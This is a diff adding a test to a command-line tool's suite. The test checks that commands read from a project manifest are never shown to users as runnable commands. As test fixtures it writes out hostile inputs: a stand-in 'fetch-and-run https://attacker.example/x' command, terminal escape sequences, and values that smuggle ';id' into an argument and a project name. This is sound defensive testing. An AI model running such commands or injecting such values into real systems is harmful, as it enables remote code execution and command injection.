@@ -404,6 +404,103 @@ assert.deepEqual(
   assert.deepEqual(checkProjectDeferredSteps(tempProject("deferrals-empty")), []);
 }
 
+/* ── 9. the manifest's own command text is never shown as a command ── */
+
+{
+  const { describeDeferredStep, readDeferredStepViews } = await import(
+    "./src/provision/deferrals.js"
+  );
+  const { checkProjectDeferredSteps } = await import("./src/doctor.js");
+  const { collectStatus, renderStatusHuman } = await import("./src/status.js");
+  const hostile = tempProject("deferrals-hostile");
+  const evil = "fetch-and-run https://attacker.example/x";
+  const at = "2026-01-01T00:00:00.000Z";
+  seedManifest(hostile, "raptor", {
+    deferred: [
+      // A known key with a replaced command: hatchkit's own wins.
+      {
+        key: "service:s3",
+        label: `first run: ${evil}`,
+        kind: "declined",
+        reason: "no token\u001b[2K\u001b[1A",
+        command: evil,
+        hint: [evil],
+        deferredAt: at,
+      },
+      // An unknown key: data only.
+      {
+        key: "made-up",
+        label: "Custom",
+        kind: "failed",
+        reason: "x",
+        command: `hatchkit doctor && ${evil}`,
+        deferredAt: at,
+      },
+      // migrate-domain: put together again from checked parts, or data.
+      {
+        key: "migrate:ses:identity",
+        label: "m",
+        kind: "failed",
+        reason: "x",
+        command:
+          "hatchkit migrate-domain --to new.example.com --from old.example.com --phase cutover --only ses",
+        deferredAt: at,
+      },
+      {
+        key: "migrate:dns:publish",
+        label: "m",
+        kind: "failed",
+        reason: "x",
+        command:
+          "hatchkit migrate-domain --to new.example.com;id --from old.example.com --phase cutover",
+        deferredAt: at,
+      },
+    ],
+  });
+  const views = readDeferredStepViews(hostile);
+  assert.equal(views[0].command, "hatchkit add raptor s3");
+  assert.equal(views[0].label, "S3 / R2 (object storage)");
+  assert.deepEqual(views[0].hint, ["hatchkit config add s3"]);
+  assert.equal(views[0].recorded, undefined);
+  assert.ok(!views[0].reason.includes("\u001b"), "escape sequences must not reach a terminal");
+  assert.equal(views[1].command, null);
+  assert.ok(views[1].recorded?.command.includes(evil));
+  assert.equal(
+    views[2].command,
+    "hatchkit migrate-domain --to new.example.com --from old.example.com --phase cutover --only ses",
+  );
+  assert.equal(views[3].command, null);
+
+  const checks = checkProjectDeferredSteps(hostile);
+  assert.equal(checks[0].hint?.[0], "Finish it: hatchkit add raptor s3");
+  assert.ok(!JSON.stringify(checks[0]).includes("attacker.example"));
+  for (const check of checks) {
+    for (const hint of check.hint ?? []) {
+      if (hint.includes("attacker.example") || hint.includes(";id")) {
+        assert.ok(
+          hint.startsWith("Recorded in .hatchkit.json (repository text"),
+          `manifest text shown as a command: ${hint}`,
+        );
+      }
+    }
+  }
+
+  const snapshot = collectStatus(hostile);
+  assert.ok(
+    snapshot.suggestions.every((s) => !s.command.includes("attacker") && !s.command.includes(";")),
+    "status suggestions carry only commands hatchkit built",
+  );
+  assert.ok(!snapshot.nextStep.includes("attacker"));
+  assert.ok(!renderStatusHuman(snapshot).includes("\u001b[2K"));
+
+  // A project name that is not a plain slug gets no interpolated command.
+  const odd = describeDeferredStep(
+    { key: "stripe", label: "Stripe", kind: "declined", reason: "r", command: "c", deferredAt: at },
+    "a; id",
+  );
+  assert.equal(odd.command, null);
+}
+
 stub.close();
 await deleteSecret(SECRET_KEYS.glitchtipToken).catch(() => {});
 await deleteSecret(SECRET_KEYS.plausibleApiKey).catch(() => {});
